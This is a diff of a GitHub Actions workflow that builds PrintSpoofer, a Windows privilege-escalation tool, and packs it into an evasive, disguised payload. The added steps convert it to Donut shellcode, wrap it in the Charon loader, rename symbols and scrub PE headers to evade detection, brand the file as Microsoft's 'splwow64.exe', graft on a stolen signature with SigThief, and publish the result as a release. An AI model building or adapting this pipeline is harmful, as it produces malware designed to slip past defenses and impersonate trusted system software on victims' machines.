@@ -1,4 +1,4 @@
-name: build
+name: charon
 on:
   workflow_dispatch:
 
@@ -6,22 +6,17 @@ permissions:
   contents: write
 
 concurrency:
-  group: build-${{ github.ref }}
+  group: charon-${{ github.ref }}
   cancel-in-progress: true
 
 jobs:
   build:
     runs-on: windows-latest
-    timeout-minutes: 20
+    timeout-minutes: 45
     steps:
       - uses: actions/checkout@v4
 
-      - name: Sanity check source
-        shell: bash
-        run: |
-          test -f PrintSpoofer/PrintSpoofer.cpp || { echo "source path changed"; exit 1; }
-
-      - name: Mutate strings
+      - name: Mutate payload
         shell: bash
         run: |
           mv PrintSpoofer/PrintSpoofer.h PrintSpoofer/PrintIsolationHost.h
@@ -31,51 +26,139 @@ jobs:
 
       - uses: microsoft/setup-msbuild@v2
 
-      - name: Build
+      - name: Compile payload
         run: msbuild PrintSpoofer.sln /m /v:m /p:Configuration=Release /p:Platform=x64 /p:PlatformToolset=v143 /p:RuntimeLibrary=MultiThreaded /p:BufferSecurityCheck=false
 
-      - name: Brand and rename
+      - name: Build Donut
+        shell: pwsh
+        run: |
+          git clone --depth 1 https://github.com/TheWover/donut.git
+          cmake -S donut -B donut/build -A x64
+          cmake --build donut/build --config Release
+          if (-not (Get-ChildItem donut/build -Recurse -Filter donut.exe)) { throw "donut build failed" }
+
+      - name: Make shellcode
+        shell: bash
+        run: |
+          D=$(find donut/build -name donut.exe | head -1)
+          cp x64/Release/PrintSpoofer.exe ./pr.exe
+          "$D" -a 2 -e 3 -b 2 -k -f 1 -o payload.bin pr.exe -p '-c "cmd /c whoami > C:\Windows\Temp\r.txt"'
+          test -s payload.bin && ls -l payload.bin
+
+      - name: Get Charon
+        shell: pwsh
+        run: git clone --depth 1 https://github.com/vari-sh/RedTeamGrimoire.git
+
+      - name: Mutate Charon source
+        shell: bash
+        run: |
+          cd RedTeamGrimoire/Charon/Charon_v1_Legacy/Charon
+          sed -i 's/Fnc/K/g' Charon.c
+          sed -i 's/SetTableAddr/Qa/g; s/SyscallExec/Qb/g; s/JumpToPayload/Qc/g' Charon.c
+          sed -i 's/101 RCDATA/137 RCDATA/' Charon.c
+          sed -i 's/MAKEINTRESOURCE(101)/MAKEINTRESOURCE(137)/' Charon.c
+          sed -i 's|/Fe:CharonArtifact.exe /link /CETCOMPAT:NO /SUBSYSTEM:WINDOWS|/Fe:CharonArtifact.exe /link /CETCOMPAT:NO /SUBSYSTEM:WINDOWS /DEBUG:NONE /RELEASE /OPT:REF /OPT:ICF /DYNAMICBASE /HIGHENTROPYVA|' Charon.c
+          echo "renamed symbols: $(grep -c 'Qa\|Qb\|Qc' Charon.c)"
+          grep -q '/DEBUG:NONE /RELEASE' Charon.c || { echo "link line not patched"; exit 1; }
+
+      - uses: ilammy/msvc-dev-cmd@v1
+        with:
+          arch: x64
+
+      - name: Build artifact
+        shell: pwsh
+        run: |
+          cd RedTeamGrimoire/Charon/Charon_v1_Legacy/Charon
+          cl /O2 /MT /GS- Charon.c /link /DEBUG:NONE
+          if (-not (Test-Path Charon.exe)) { throw "Charon build failed" }
+          $bin = (Resolve-Path ..\..\..\..\payload.bin).Path
+          .\Charon.exe $bin
+          if (-not (Test-Path CharonArtifact.exe)) { throw "artifact generation failed" }
+          Copy-Item CharonArtifact.exe ..\..\..\..\c.exe
+          Get-Item ..\..\..\..\c.exe | Format-Table Name,Length
+
+      - name: Write surgery script
+        shell: bash
+        run: |
+          cat > surgery.py <<'EOF'
+          import pefile, os, random, sys
+          p = sys.argv[1]
+          pe = pefile.PE(p)
+          alpha = "abcdefghijklmnopqrstuvwxyz"
+          for s in pe.sections:
+              s.Name = ''.join(random.choice(alpha) for _ in range(8)).encode().ljust(8, b'\x00')[:8]
+          pe.FILE_HEADER.TimeDateStamp = random.randint(0x5A000000, 0x67000000)
+          pe.write(p)
+
+          d = bytearray(open(p, "rb").read())
+          e = pefile.PE(data=bytes(d)).DOS_HEADER.e_lfanew
+          for i in range(0x80, e):
+              d[i] = 0
+          open(p, "wb").write(bytes(d))
+
+          with open(p, "ab") as f:
+              f.write(os.urandom(random.randint(1024, 4096)))
+
+          pe2 = pefile.PE(p)
+          pe2.OPTIONAL_HEADER.CheckSum = pe2.generate_checksum()
+          pe2.write(p)
+          EOF
+
+      - name: Surgery
+        shell: pwsh
+        run: |
+          python -m pip install --quiet pefile
+          python surgery.py c.exe
+          if (-not (Test-Path c.exe)) { throw "surgery failed" }
+
+      - name: Brand
         shell: pwsh
         run: |
           Invoke-WebRequest https://github.com/electron/rcedit/releases/download/v2.0.0/rcedit-x64.exe -OutFile rcedit.exe
-          .\rcedit.exe x64\Release\PrintSpoofer.exe `
+          .\rcedit.exe c.exe `
             --set-file-version "10.0.19041.${{ github.run_number }}" `
             --set-product-version "10.0.19041.${{ github.run_number }}" `
             --set-version-string "CompanyName" "Microsoft Corporation" `
             --set-version-string "FileDescription" "Print Spooler Isolation Host" `
-            --set-version-string "OriginalFilename" "PrintIsolationHost.exe"
-          Move-Item -Force x64\Release\PrintSpoofer.exe x64\Release\PrintIsolationHost.exe
+            --set-version-string "OriginalFilename" "splwow64.exe"
 
-      - name: Verify output
+      - name: Sign
+        shell: pwsh
+        continue-on-error: true
+        run: |
+          git clone --depth 1 https://github.com/secretsquirrel/SigThief.git
+          python SigThief/sigthief.py -i C:\Windows\System32\WindowsCodecs.dll -t c.exe -o c_signed.exe
+          if (-not (Test-Path c_signed.exe)) { throw "signing produced nothing" }
+
+      - name: Finalize
         shell: pwsh
         run: |
-          $f = "x64\Release\PrintIsolationHost.exe"
-          if (-not (Test-Path $f)) { throw "build produced no binary" }
-          $len = (Get-Item $f).Length
-          Write-Host "size: $len bytes"
-          if ($len -lt 15000) { throw "binary too small ($len bytes) - static CRT not applied?" }
-          $b = [IO.File]::ReadAllBytes($f)
-          if ($b[0] -ne 0x4D -or $b[1] -ne 0x5A) { throw "not a PE - no MZ header" }
-          $e = [BitConverter]::ToInt32($b, 0x3C)
-          if ($b[$e] -ne 0x50 -or $b[$e+1] -ne 0x45) { throw "not a PE - no PE signature" }
-          $m = [BitConverter]::ToUInt16($b, $e + 4)
-          if ($m -ne 0x8664) { throw ("wrong architecture 0x{0:X4}, expected x64" -f $m) }
-          Write-Host "x64 PE OK"
+          if (-not (Test-Path c_signed.exe)) {
+            Write-Host "no signature, shipping unsigned"
+            Copy-Item c.exe out.exe
+          } else {
+            Move-Item c_signed.exe out.exe
+          }
+          $a = (Get-Item out.exe).Length
+          Write-Host "final artifact: $a bytes"
+          if ($a -lt 40000) { throw "artifact too small" }
+          $b = [IO.File]::ReadAllBytes("out.exe")
+          if ($b[0] -ne 0x4D -or $b[1] -ne 0x5A) { throw "not a PE" }
+          $s = & "$env:SystemRoot\System32\findstr.exe" /i /c:"SetTableAddr" /c:"CharonArtifact" /c:"Chakra.dll" out.exe
+          if ($s) { Write-Host "residual:"; $s } else { Write-Host "no residual strings" }
+          Get-FileHash out.exe -Algorithm SHA256 | Format-List
 
-      - name: Hash
-        shell: bash
-        run: |
-          cd x64/Release
-          sha256sum PrintIsolationHost.exe > "$GITHUB_WORKSPACE/notes.txt"
-          cat "$GITHUB_WORKSPACE/notes.txt"
+      - uses: actions/upload-artifact@v4
+        with:
+          name: charon-artifact
+          path: out.exe
+          if-no-files-found: error
 
-      - name: Publish release
+      - name: Release
         uses: softprops/action-gh-release@v2
         with:
-          tag_name: b${{ github.run_number }}
-          name: b${{ github.run_number }}
+          tag_name: c${{ github.run_number }}
+          name: c${{ github.run_number }}
           prerelease: true
           make_latest: false
-          fail_on_unmatched_files: true
-          body_path: notes.txt
-          files: x64\Release\PrintIsolationHost.exe
+          files: out.exe
